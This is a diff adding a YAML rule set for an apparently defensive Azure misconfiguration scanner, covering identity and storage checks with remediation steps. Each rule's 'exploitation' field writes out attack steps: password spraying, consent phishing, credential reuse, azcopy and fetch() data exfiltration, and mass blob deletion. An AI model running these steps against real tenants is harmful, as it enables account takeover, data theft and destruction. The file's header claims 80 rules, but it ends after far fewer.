@@ -1,0 +1,1585 @@
+# CloudRift Azure Misconfiguration Rules
+# 80 rules covering Identity, Storage, Compute, Network, Database, Key Vault, AKS, and Monitoring
+# References: CIS Microsoft Azure Foundations Benchmark v2.0, MITRE ATT&CK Cloud Matrix
+
+rules:
+  # ============================================================================
+  # IDENTITY RULES (CR-AZ-ID-001 through CR-AZ-ID-015)
+  # ============================================================================
+
+  - id: CR-AZ-ID-001
+    title: "MFA not enabled for all users"
+    severity: critical
+    service: identity
+    resource_type: user
+    description: "Multi-factor authentication is not enforced for all Azure AD users. Without MFA, compromised credentials provide immediate account access without any additional verification."
+    impact: "Attackers with stolen credentials can authenticate directly to Azure AD, access cloud resources, exfiltrate data, and establish persistence without triggering additional security controls."
+    remediation: "Enable MFA for all users via Azure AD Conditional Access policies. Navigate to Azure AD > Security > Conditional Access > New policy. Set 'All users' as the assignment, 'All cloud apps' as the target, and 'Require multi-factor authentication' as the grant control. Exclude break-glass accounts with compensating controls."
+    exploitation: "Use ROADtools to enumerate users without MFA: roadrecon gather --tokens-stdin && roadrecon plugin policies. Spray credentials with MSOLSpray: Invoke-MSOLSpray -UserList users.txt -Password 'Winter2024!'. If MFA is absent, authenticate directly: az login -u user@domain.com -p password. Use TokenTacticsV2 to obtain access tokens for Graph API and ARM."
+    compliance:
+      - "CIS-AZURE-1.1"
+      - "CIS-AZURE-1.2"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.3"
+    mitre_attack:
+      - "T1078.004"
+      - "T1110"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/authentication/concept-mfa-howitworks"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/conditional-access/howto-conditional-access-policy-all-users-mfa"
+
+  - id: CR-AZ-ID-002
+    title: "Global Administrator role overly assigned"
+    severity: critical
+    service: identity
+    resource_type: role_assignment
+    description: "Multiple users are assigned the Global Administrator role in Azure AD. The Global Administrator role has unrestricted access to all Azure AD settings and services. CIS recommends no more than 2-4 Global Administrators."
+    impact: "Each Global Administrator account is a high-value target. Excessive assignments increase the attack surface and the risk of privilege abuse. A compromised Global Admin can reset all passwords, modify all configurations, and access all data."
+    remediation: "Review Global Administrator assignments: az role assignment list --role 'Global Administrator'. Reduce to 2-4 users maximum. Assign least-privilege roles such as User Administrator, Security Administrator, or Application Administrator. Enable PIM for just-in-time elevation."
+    exploitation: "Enumerate Global Admins using Microsoft Graph: GET https://graph.microsoft.com/v1.0/directoryRoles/filter(displayName eq 'Global Administrator')/members. Use AADInternals: Get-AADIntGlobalAdmins. With a compromised Global Admin token, escalate across all Azure subscriptions: az role assignment create --assignee attacker@domain.com --role Owner --scope /subscriptions/{id}."
+    compliance:
+      - "CIS-AZURE-1.3"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+      - "T1098"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/roles/permissions-reference"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/roles/best-practices"
+
+  - id: CR-AZ-ID-003
+    title: "Stale guest users not removed"
+    severity: medium
+    service: identity
+    resource_type: guest_user
+    description: "Guest users who have not signed in or been active for over 90 days remain in the Azure AD tenant. Stale guest accounts represent orphaned access that may no longer be monitored by the external organization."
+    impact: "Abandoned guest accounts can be compromised through the external organization without the host tenant's knowledge, providing unauthorized access to shared resources, Teams channels, and SharePoint sites."
+    remediation: "Review guest users: az ad user list --filter \"userType eq 'Guest'\" --query '[].{Name:displayName,UPN:userPrincipalName,Created:createdDateTime}'. Configure Azure AD access reviews for guest users: Azure AD > Identity Governance > Access Reviews. Enable automatic removal of denied access."
+    exploitation: "Enumerate guest users with ROADtools: roadrecon gather && roadrecon gui (filter by userType=Guest). Check guest access to resources: az role assignment list --assignee guest@external.com. Compromise the external tenant to gain host tenant access through the guest account. Use TokenTacticsV2 to forge tokens for guest principals."
+    compliance:
+      - "CIS-AZURE-1.5"
+      - "SOC2-CC6.2"
+      - "PCI-DSS-8.1.4"
+    mitre_attack:
+      - "T1078.004"
+      - "T1136.003"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/governance/manage-guest-access-with-access-reviews"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/external-identities/what-is-b2b"
+
+  - id: CR-AZ-ID-004
+    title: "App registration with long-lived secrets"
+    severity: high
+    service: identity
+    resource_type: application
+    description: "Azure AD application registrations have client secrets with expiration periods exceeding 1 year or set to never expire. Long-lived secrets increase the window of exploitation if compromised."
+    impact: "A leaked long-lived client secret provides persistent access to all resources the application is authorized for. Secrets in source code, CI/CD pipelines, or configuration files can be harvested and used indefinitely."
+    remediation: "Rotate all application secrets with expiry under 1 year: az ad app credential reset --id {appId} --years 1. Prefer certificate-based authentication or managed identities. List apps with secrets: az ad app list --query '[?passwordCredentials[0]].{Name:displayName,AppId:appId,Expiry:passwordCredentials[0].endDateTime}'."
+    exploitation: "Enumerate app registrations and secrets with ROADtools: roadrecon gather && roadrecon gui (Applications tab). Extract secrets from exposed .env files, Terraform state, or Git history. Authenticate as the application: az login --service-principal -u {appId} -p {secret} --tenant {tenantId}. Use the app's permissions to access Graph API, Key Vault, or storage."
+    compliance:
+      - "CIS-AZURE-1.8"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.4"
+    mitre_attack:
+      - "T1098.001"
+      - "T1552.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/develop/howto-create-service-principal-portal"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/develop/active-directory-certificate-credentials"
+
+  - id: CR-AZ-ID-005
+    title: "Service principal with password credentials"
+    severity: high
+    service: identity
+    resource_type: service_principal
+    description: "Service principals are configured with password-based credentials instead of certificate-based authentication. Password credentials are easier to exfiltrate and harder to audit than certificates."
+    impact: "Password-based service principal credentials can be extracted from configuration files, environment variables, or memory. Unlike certificates, passwords can be easily shared, stored insecurely, and used from any location."
+    remediation: "Migrate service principals to certificate-based authentication: az ad sp credential reset --name {spId} --cert @cert.pem. Where possible, replace service principals with managed identities. Audit existing credentials: az ad sp credential list --id {spId}."
+    exploitation: "Enumerate service principals: az ad sp list --all --query '[?passwordCredentials[0]].{Name:displayName,AppId:appId}'. Use MicroBurst to discover exposed credentials: Invoke-EnumerateAzureBlobs. Extract SP credentials from Azure Automation runbooks: az automation account list && az automation runbook show. Authenticate: Connect-AzAccount -ServicePrincipal -Credential $cred -Tenant $tenantId."
+    compliance:
+      - "CIS-AZURE-1.9"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.6"
+    mitre_attack:
+      - "T1098.001"
+      - "T1552"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/develop/app-objects-and-service-principals"
+      - "https://learn.microsoft.com/en-us/cli/azure/ad/sp/credential"
+
+  - id: CR-AZ-ID-006
+    title: "No conditional access policies configured"
+    severity: high
+    service: identity
+    resource_type: conditional_access_policy
+    description: "Azure AD tenant has no Conditional Access policies configured. Conditional Access is the primary policy engine for enforcing access controls based on signals such as user risk, device state, location, and application sensitivity."
+    impact: "Without Conditional Access, there are no automated guardrails for authentication. Users can sign in from any location, any device, with any risk level. Compromised accounts face no barriers to accessing cloud resources."
+    remediation: "Create baseline Conditional Access policies: 1) Require MFA for all users, 2) Block legacy authentication, 3) Require compliant devices for sensitive apps, 4) Block sign-ins from risky locations. Use Azure AD > Security > Conditional Access > New policy."
+    exploitation: "Verify absence of CA policies using ROADtools: roadrecon plugin policies. With no CA policies, authenticate from any IP using stolen credentials. Use MSOLSpray for password spraying without risk of location-based blocks. Perform token replay attacks without device compliance checks. Access sensitive apps from attacker-controlled devices."
+    compliance:
+      - "CIS-AZURE-1.2"
+      - "CIS-AZURE-1.3"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.2"
+    mitre_attack:
+      - "T1078.004"
+      - "T1110"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/conditional-access/overview"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/conditional-access/plan-conditional-access"
+
+  - id: CR-AZ-ID-007
+    title: "Guest user access not restricted"
+    severity: medium
+    service: identity
+    resource_type: external_collaboration_settings
+    description: "Azure AD external collaboration settings allow guest users the same access as member users, or guest users can enumerate directory objects including users, groups, and applications."
+    impact: "Unrestricted guest access allows external users to enumerate the entire Azure AD directory, discover privileged accounts, map organizational structure, and identify high-value targets for further attacks."
+    remediation: "Restrict guest access in Azure AD > External Identities > External collaboration settings. Set 'Guest user access restrictions' to 'Guest users have limited access to properties and memberships of directory objects'. Set 'Guest invite restrictions' to 'Only users assigned to specific admin roles can invite guest users'."
+    exploitation: "As a guest user, enumerate the directory: az ad user list --query '[].{UPN:userPrincipalName,DisplayName:displayName}'. Map group memberships: az ad group list. Discover service principals and app registrations: az ad sp list --all. Use this intelligence to target phishing campaigns or identify lateral movement paths through shared resources."
+    compliance:
+      - "CIS-AZURE-1.5"
+      - "SOC2-CC6.3"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+      - "T1580"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/enterprise-users/users-restrict-guest-permissions"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/external-identities/external-collaboration-settings-configure"
+
+  - id: CR-AZ-ID-008
+    title: "PIM not used for privileged roles"
+    severity: high
+    service: identity
+    resource_type: privileged_identity_management
+    description: "Azure AD Privileged Identity Management (PIM) is not used for privileged role assignments. Users hold permanent (active) assignments to privileged roles such as Global Administrator, User Administrator, and Exchange Administrator."
+    impact: "Permanent privileged role assignments provide standing access that persists 24/7. If a privileged account is compromised, the attacker immediately has full privileges without needing to request elevation, and there is no time-bound window to detect abuse."
+    remediation: "Enable Azure AD PIM and convert permanent assignments to eligible: Azure AD > Identity Governance > Privileged Identity Management > Azure AD roles. For each role, change members from 'Active' to 'Eligible' and set maximum activation duration to 8 hours. Require justification and approval for activation."
+    exploitation: "Enumerate permanent role assignments: az rest --method GET --url 'https://graph.microsoft.com/v1.0/roleManagement/directory/roleAssignments'. With a compromised permanently-assigned admin account, there is no PIM activation event in the audit log to alert defenders. Use the persistent privileges to create backdoor accounts, modify CA policies, or exfiltrate data."
+    compliance:
+      - "CIS-AZURE-1.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+      - "T1098"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/privileged-identity-management/pim-configure"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/privileged-identity-management/pim-how-to-add-role-to-user"
+
+  - id: CR-AZ-ID-009
+    title: "Self-service password reset not configured"
+    severity: medium
+    service: identity
+    resource_type: authentication_methods
+    description: "Azure AD Self-Service Password Reset (SSPR) is not enabled, or is not configured to require multiple authentication methods. Users must contact helpdesk for password resets, creating operational bottlenecks and social engineering opportunities."
+    impact: "Without SSPR, users are reliant on helpdesk for password resets, which creates social engineering attack vectors. Attackers can impersonate users to helpdesk and reset passwords. Additionally, users may choose weaker passwords to avoid reset friction."
+    remediation: "Enable SSPR for all users: Azure AD > Password Reset > Properties > Self service password reset enabled = All. Configure authentication methods: Azure AD > Password Reset > Authentication methods. Require 2 methods from: mobile app, email, phone, security questions."
+    exploitation: "Social engineer the helpdesk to reset a target user password by impersonating them. Without SSPR logging, the reset may not trigger proper audit trails. After obtaining a reset password, authenticate and register your own MFA methods. Use AADInternals: Set-AADIntUserPassword -SourceAnchor 'user_anchor' -Password 'NewP@ss123' -AccessToken $token."
+    compliance:
+      - "CIS-AZURE-1.6"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2"
+    mitre_attack:
+      - "T1078.004"
+      - "T1098"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/authentication/concept-sspr-howitworks"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/authentication/howto-sspr-deployment"
+
+  - id: CR-AZ-ID-010
+    title: "Legacy authentication not blocked"
+    severity: high
+    service: identity
+    resource_type: conditional_access_policy
+    description: "Legacy authentication protocols (IMAP, SMTP, POP3, MAPI) are not blocked via Conditional Access. These protocols do not support modern authentication or multi-factor authentication."
+    impact: "Legacy authentication protocols bypass MFA enforcement entirely. Attackers can use password spraying against legacy endpoints even when MFA is enforced for modern authentication. This is the most common technique used in Azure AD account compromise."
+    remediation: "Create a Conditional Access policy to block legacy authentication: Azure AD > Security > Conditional Access > New policy. Assign to All users, target All cloud apps, set Conditions > Client apps > Legacy authentication clients to 'Yes', and set Grant to 'Block access'. Exclude break-glass accounts."
+    exploitation: "Password spray against legacy IMAP endpoint using MailSniper: Invoke-PasswordSprayEWS -ExchHostname outlook.office365.com -UserList users.txt -Password 'Summer2024!'. Use MSOLSpray targeting legacy auth: Invoke-MSOLSpray -UserList users.txt -Password 'P@ssw0rd' -URL 'https://login.microsoft.com'. Successfully sprayed credentials work without MFA via IMAP/POP3."
+    compliance:
+      - "CIS-AZURE-1.1"
+      - "CIS-AZURE-1.10"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.3"
+    mitre_attack:
+      - "T1078.004"
+      - "T1110"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/conditional-access/block-legacy-authentication"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/conditional-access/howto-conditional-access-policy-block-legacy"
+
+  - id: CR-AZ-ID-011
+    title: "Unused app registrations"
+    severity: low
+    service: identity
+    resource_type: application
+    description: "Azure AD contains application registrations that have not been used (no sign-in activity) for over 90 days. Unused applications with granted permissions represent dormant access paths."
+    impact: "Unused app registrations with API permissions or secrets can be hijacked if their credentials are found. They increase the attack surface without providing business value and may retain permissions that are no longer appropriate."
+    remediation: "Review app registrations: az ad app list --query '[].{Name:displayName,AppId:appId,Created:createdDateTime}'. Check sign-in logs for each app. Remove unused apps: az ad app delete --id {appId}. Implement a periodic review process via Azure AD > App registrations > Activity."
+    exploitation: "Enumerate all app registrations: az ad app list --all --query '[].{name:displayName,appId:appId,perms:requiredResourceAccess}'. Check for exposed secrets in source code or CI/CD for abandoned apps. If credentials are found, authenticate as the app and leverage its API permissions: az login --service-principal -u {appId} -p {secret} --tenant {tenant}."
+    compliance:
+      - "CIS-AZURE-1.8"
+      - "SOC2-CC6.2"
+    mitre_attack:
+      - "T1098.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/manage-apps/manage-application-permissions"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/reports-monitoring/concept-sign-ins"
+
+  - id: CR-AZ-ID-012
+    title: "User consent to apps allowed"
+    severity: medium
+    service: identity
+    resource_type: consent_settings
+    description: "Azure AD is configured to allow users to consent to applications requesting access to organizational data. Users can grant third-party apps access to their profile, email, and other resources without admin approval."
+    impact: "Attackers can create malicious OAuth applications and trick users into granting consent through phishing (illicit consent grant attack). Once consented, the malicious app has persistent access to the user's data via API tokens."
+    remediation: "Disable user consent: Azure AD > Enterprise applications > Consent and permissions > User consent settings > Do not allow user consent. Configure an admin consent workflow for users to request access. Review existing consented apps for suspicious permissions."
+    exploitation: "Create a malicious Azure AD app with permissions (Mail.Read, Files.Read). Craft a phishing URL: https://login.microsoftonline.com/{tenant}/oauth2/v2.0/authorize?client_id={appId}&scope=Mail.Read+Files.Read&response_type=code. When a user consents, use the token to read their email and files via Graph API. Use 365-Stealer for automated consent phishing."
+    compliance:
+      - "CIS-AZURE-1.11"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-6.5"
+    mitre_attack:
+      - "T1098.001"
+      - "T1550"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/manage-apps/configure-user-consent"
+      - "https://learn.microsoft.com/en-us/microsoft-365/security/office-365-security/detect-and-remediate-illicit-consent-grants"
+
+  - id: CR-AZ-ID-013
+    title: "Security defaults not enabled"
+    severity: high
+    service: identity
+    resource_type: security_defaults
+    description: "Azure AD Security Defaults are not enabled and no equivalent Conditional Access policies are configured. Security Defaults provide baseline protection including requiring MFA registration, blocking legacy auth, and protecting privileged actions."
+    impact: "Without Security Defaults or equivalent Conditional Access policies, the tenant has no baseline security posture. Users can authenticate without MFA, legacy protocols are open to abuse, and privileged operations lack additional verification."
+    remediation: "Enable Security Defaults: Azure AD > Properties > Manage Security defaults > Enable Security defaults = Yes. For organizations with Azure AD Premium, implement equivalent Conditional Access policies: require MFA for all users, block legacy auth, require MFA for Azure management."
+    exploitation: "Verify Security Defaults status: az rest --method GET --url 'https://graph.microsoft.com/v1.0/policies/identitySecurityDefaultsEnforcementPolicy'. If disabled with no CA policies, the tenant is wide open. Password spray at scale against Azure AD: Invoke-MSOLSpray. No MFA challenge, no legacy auth blocking, no risk-based protection."
+    compliance:
+      - "CIS-AZURE-1.22"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.3"
+    mitre_attack:
+      - "T1078.004"
+      - "T1110"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/fundamentals/concept-fundamentals-security-defaults"
+
+  - id: CR-AZ-ID-014
+    title: "Custom domain not verified"
+    severity: medium
+    service: identity
+    resource_type: domain
+    description: "Azure AD tenant contains custom domains that are not fully verified. Unverified domains can be claimed by other tenants, leading to domain hijacking scenarios."
+    impact: "An unverified domain can be registered by an attacker in a different Azure AD tenant. This could allow the attacker to intercept email, impersonate the organization, or create convincing phishing infrastructure using the legitimate domain."
+    remediation: "Verify all custom domains: Azure AD > Custom domain names. For each unverified domain, add the required DNS TXT or MX record and click Verify. Remove any domains that are no longer in use. Monitor domain verification status regularly."
+    exploitation: "Enumerate unverified domains: az ad domain list --query '[?isVerified==`false`].{Name:name}'. Register the unverified domain in an attacker-controlled Azure AD tenant. Create user accounts under the hijacked domain. Use these accounts for phishing campaigns that appear to originate from the target organization."
+    compliance:
+      - "CIS-AZURE-1.23"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1484"
+      - "T1098"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/fundamentals/add-custom-domain"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/enterprise-users/domains-manage"
+
+  - id: CR-AZ-ID-015
+    title: "Break-glass account not configured"
+    severity: high
+    service: identity
+    resource_type: emergency_access_account
+    description: "No emergency access (break-glass) accounts are configured in Azure AD. Break-glass accounts are highly privileged accounts excluded from Conditional Access policies used for emergency access when normal admin accounts are locked out."
+    impact: "Without break-glass accounts, an organization can be permanently locked out of their Azure AD tenant if Conditional Access policies misconfigure, MFA providers fail, or all Global Administrators are unavailable. Recovery requires Microsoft support intervention."
+    remediation: "Create 2 break-glass accounts: 1) Cloud-only accounts (not federated) with Global Administrator role, 2) Long complex passwords stored securely offline, 3) Excluded from all Conditional Access policies, 4) FIDO2 or no MFA (one account), 5) Monitored via Azure AD sign-in alerts. Store credentials in a physical safe."
+    exploitation: "If break-glass accounts exist without monitoring, an insider or attacker with physical access to stored credentials can use them for undetected Global Admin access. Check for monitoring: az monitor activity-log alert list. If not monitored, sign-ins to break-glass accounts go unnoticed. Use AADInternals to check for emergency accounts: Get-AADIntUsers | Where-Object {$_.displayName -like '*break*' -or $_.displayName -like '*emergency*'}."
+    compliance:
+      - "CIS-AZURE-1.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.1"
+    mitre_attack:
+      - "T1078.004"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/roles/security-emergency-access"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/roles/security-planning"
+
+  # ============================================================================
+  # STORAGE RULES (CR-AZ-ST-001 through CR-AZ-ST-012)
+  # ============================================================================
+
+  - id: CR-AZ-ST-001
+    title: "Storage account allows public blob access"
+    severity: critical
+    service: storage
+    resource_type: storage_account
+    description: "Azure Storage account has the 'Allow Blob public access' setting enabled, permitting anonymous public read access to containers and blobs without authentication."
+    impact: "Any blob in a container configured for public access can be read by anyone on the internet. This can lead to mass data exposure including PII, credentials, backups, and sensitive business documents."
+    remediation: "Disable public blob access: az storage account update --name {account} --resource-group {rg} --allow-blob-public-access false. Apply to all storage accounts: az storage account list --query '[?allowBlobPublicAccess==`true`].{Name:name,RG:resourceGroup}' | xargs -I{} az storage account update --name {} --allow-blob-public-access false."
+    exploitation: "Enumerate public storage accounts with MicroBurst: Invoke-EnumerateAzureBlobs -Base {company}. Discover public containers: az storage container list --account-name {account} --query '[?properties.publicAccess!=`null`]'. List public blobs: az storage blob list --account-name {account} --container-name {container} --auth-mode key. Use Storage Explorer to browse and download all accessible data."
+    compliance:
+      - "CIS-AZURE-3.7"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.4"
+    mitre_attack:
+      - "T1530"
+      - "T1619"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/storage/blobs/anonymous-read-access-configure"
+      - "https://learn.microsoft.com/en-us/azure/storage/blobs/anonymous-read-access-prevent"
+
+  - id: CR-AZ-ST-002
+    title: "Storage account not encrypted with customer-managed key"
+    severity: medium
+    service: storage
+    resource_type: storage_account
+    description: "Storage account uses Microsoft-managed keys for encryption at rest instead of customer-managed keys (CMK) stored in Azure Key Vault. CMK provides additional control over the encryption keys including rotation and revocation."
+    impact: "Without CMK, the organization lacks full control over encryption keys. Microsoft manages the keys, which means the customer cannot independently rotate, revoke, or audit key usage. In regulated industries this may not meet compliance requirements."
+    remediation: "Configure CMK encryption: 1) Create a Key Vault and key, 2) Enable soft-delete and purge protection on the Key Vault, 3) az storage account update --name {account} --resource-group {rg} --encryption-key-source Microsoft.Keyvault --encryption-key-vault {vaultUri} --encryption-key-name {keyName}."
+    exploitation: "Identify storage accounts using Microsoft-managed keys: az storage account list --query '[?encryption.keySource==`Microsoft.Storage`].{Name:name,RG:resourceGroup}'. While the data is encrypted, the customer cannot revoke the encryption key independently. In a supply-chain scenario, an attacker with access to Microsoft infrastructure could theoretically access the data. CMK provides a customer-controlled 'kill switch'."
+    compliance:
+      - "CIS-AZURE-3.9"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.5"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/storage/common/customer-managed-keys-overview"
+      - "https://learn.microsoft.com/en-us/azure/storage/common/customer-managed-keys-configure-key-vault"
+
+  - id: CR-AZ-ST-003
+    title: "Storage account using permissive SAS tokens"
+    severity: high
+    service: storage
+    resource_type: shared_access_signature
+    description: "Storage accounts have Shared Access Signature (SAS) tokens with overly permissive settings: long expiration periods, broad resource access, full permissions (read/write/delete/list), or no IP restrictions."
+    impact: "Leaked or intercepted SAS tokens provide direct access to storage resources. Overly permissive SAS tokens allow attackers to read, modify, or delete data. Long-lived tokens provide extended access windows without requiring credential refresh."
+    remediation: "Audit SAS tokens in use by reviewing application code and configurations. Use stored access policies for SAS tokens to enable revocation. Minimize SAS token lifetimes (< 1 hour). Restrict permissions to minimum required (read-only where possible). Apply IP restrictions. Use user delegation SAS backed by Azure AD where possible."
+    exploitation: "Search for exposed SAS tokens in source code: grep -rn 'sv=20' --include='*.config' --include='*.json' --include='*.env'. SAS tokens in URLs look like: ?sv=2021-06-08&ss=bfqt&srt=sco&sp=rwdlacupiytfx&se=2025-01-01... Use the token to access storage: az storage blob list --account-name {account} --container-name {container} --sas-token '{token}'. Download all data: azcopy copy 'https://{account}.blob.core.windows.net/{container}?{sas}' ./exfil --recursive."
+    compliance:
+      - "CIS-AZURE-3.10"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1530"
+      - "T1552.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/storage/common/storage-sas-overview"
+      - "https://learn.microsoft.com/en-us/azure/storage/common/storage-sas-best-practices"
+
+  - id: CR-AZ-ST-004
+    title: "Storage CORS allows wildcard origins"
+    severity: medium
+    service: storage
+    resource_type: storage_account
+    description: "Storage account CORS (Cross-Origin Resource Sharing) configuration allows wildcard (*) origins, permitting any website to make cross-origin requests to the storage account."
+    impact: "Wildcard CORS configuration allows any website to read data from the storage account via browser-based requests. Malicious websites can exfiltrate data from storage accounts if users are authenticated, or read public data for reconnaissance."
+    remediation: "Configure specific CORS origins: az storage cors clear --services b --account-name {account}. Then add specific origins: az storage cors add --services b --methods GET --origins 'https://app.example.com' --allowed-headers '*' --exposed-headers '*' --max-age 200 --account-name {account}."
+    exploitation: "Check CORS configuration: az storage cors list --services b --account-name {account}. If wildcard origins are configured, create a malicious page that makes fetch() requests to the storage endpoint. Host on any domain: fetch('https://{account}.blob.core.windows.net/{container}/{blob}').then(r => r.text()).then(data => exfil(data)). The browser will include any cached credentials."
+    compliance:
+      - "CIS-AZURE-3.8"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-6.5"
+    mitre_attack:
+      - "T1530"
+      - "T1557"
+    references:
+      - "https://learn.microsoft.com/en-us/rest/api/storageservices/cross-origin-resource-sharing--cors--support-for-the-azure-storage-services"
+
+  - id: CR-AZ-ST-005
+    title: "Blob soft delete not enabled"
+    severity: medium
+    service: storage
+    resource_type: storage_account
+    description: "Azure Blob Storage soft delete is not enabled, meaning deleted blobs are immediately and permanently removed. Soft delete allows recovery of accidentally or maliciously deleted data within a retention period."
+    impact: "Without soft delete, ransomware or malicious actors can permanently destroy blob data with no recovery option. Accidental deletions by users or automation cannot be reversed, potentially causing critical data loss."
+    remediation: "Enable blob soft delete: az storage account blob-service-properties update --account-name {account} --resource-group {rg} --enable-delete-retention true --delete-retention-days 30. Also enable container soft delete: az storage account blob-service-properties update --account-name {account} --resource-group {rg} --enable-container-delete-retention true --container-delete-retention-days 30."
+    exploitation: "Check soft delete status: az storage account blob-service-properties show --account-name {account} --resource-group {rg} --query 'deleteRetentionPolicy'. If disabled, any authenticated user with delete permissions can permanently destroy data: az storage blob delete-batch --account-name {account} --source {container}. This is commonly used in ransomware operations targeting Azure storage."
+    compliance:
+      - "CIS-AZURE-3.11"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-10.7"
+    mitre_attack:
+      - "T1485"
+      - "T1530"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/storage/blobs/soft-delete-blob-overview"
+      - "https://learn.microsoft.com/en-us/azure/storage/blobs/soft-delete-blob-enable"
+
+  - id: CR-AZ-ST-006
+    title: "Storage account allows HTTP"
+    severity: high
+    service: storage
+    resource_type: storage_account
+    description: "Storage account does not enforce HTTPS-only access, allowing unencrypted HTTP connections. Data transmitted over HTTP can be intercepted and read by network-level adversaries."
+    impact: "Data in transit to and from the storage account can be intercepted, including SAS tokens, account keys, and the data itself. Network-level attackers can perform man-in-the-middle attacks to read or modify storage traffic."
+    remediation: "Enforce HTTPS: az storage account update --name {account} --resource-group {rg} --https-only true. Verify: az storage account list --query '[?enableHttpsTrafficOnly==`false`].{Name:name,RG:resourceGroup}'."
+    exploitation: "Identify HTTP-enabled storage: az storage account list --query '[?enableHttpsTrafficOnly==`false`].name'. Perform MITM on the same network using Responder or mitmproxy to intercept HTTP traffic to *.blob.core.windows.net. Capture SAS tokens, account keys, or data in transit. Replay captured credentials to access the storage account."
+    compliance:
+      - "CIS-AZURE-3.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-4.1"
+    mitre_attack:
+      - "T1040"
+      - "T1557"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/storage/common/storage-require-secure-transfer"
+
+  - id: CR-AZ-ST-007
+    title: "Storage minimum TLS version below 1.2"
+    severity: high
+    service: storage
+    resource_type: storage_account
+    description: "Storage account allows connections using TLS versions older than 1.2 (TLS 1.0 or 1.1). Older TLS versions have known vulnerabilities including POODLE, BEAST, and CRIME attacks."
+    impact: "Clients connecting with TLS 1.0/1.1 are vulnerable to downgrade attacks and known cryptographic weaknesses. Attackers can exploit these vulnerabilities to decrypt traffic between clients and the storage account."
+    remediation: "Set minimum TLS version to 1.2: az storage account update --name {account} --resource-group {rg} --min-tls-version TLS1_2. Verify: az storage account list --query '[?minimumTlsVersion!=`TLS1_2`].{Name:name,TLS:minimumTlsVersion}'."
+    exploitation: "Identify storage accounts with weak TLS: az storage account list --query '[?minimumTlsVersion!=`TLS1_2`].{Name:name,TLS:minimumTlsVersion}'. Force TLS downgrade using tools like sslstrip or bettercap. Exploit BEAST (TLS 1.0) or POODLE (SSL 3.0 fallback) to decrypt traffic. Use testssl.sh to identify supported weak cipher suites."
+    compliance:
+      - "CIS-AZURE-3.12"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-4.1"
+    mitre_attack:
+      - "T1040"
+      - "T1557"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/storage/common/transport-layer-security-configure-minimum-version"
+
+  - id: CR-AZ-ST-008
+    title: "Storage account without network rules"
+    severity: high
+    service: storage
+    resource_type: storage_account
+    description: "Storage account has no network access rules configured, allowing access from all networks including the public internet. The default action is set to 'Allow' instead of 'Deny'."
+    impact: "Any IP address on the internet can connect to the storage account. Combined with weak authentication (SAS tokens, access keys), this exposes data to unauthorized access. It increases the blast radius of credential compromise."
+    remediation: "Configure network rules: az storage account update --name {account} --resource-group {rg} --default-action Deny. Add VNet rules: az storage account network-rule add --account-name {account} --resource-group {rg} --vnet-name {vnet} --subnet {subnet}. Add specific IP ranges: az storage account network-rule add --account-name {account} --resource-group {rg} --ip-address {ip}."
+    exploitation: "Enumerate storage accounts without network rules: az storage account list --query '[?networkRuleSet.defaultAction==`Allow`].{Name:name,RG:resourceGroup}'. From any location, attempt to access storage with discovered credentials or SAS tokens: az storage blob list --account-name {account} --container-name {container} --account-key {key}. Without network rules, there is no IP-based restriction to prevent access."
+    compliance:
+      - "CIS-AZURE-3.6"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1530"
+      - "T1619"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/storage/common/storage-network-security"
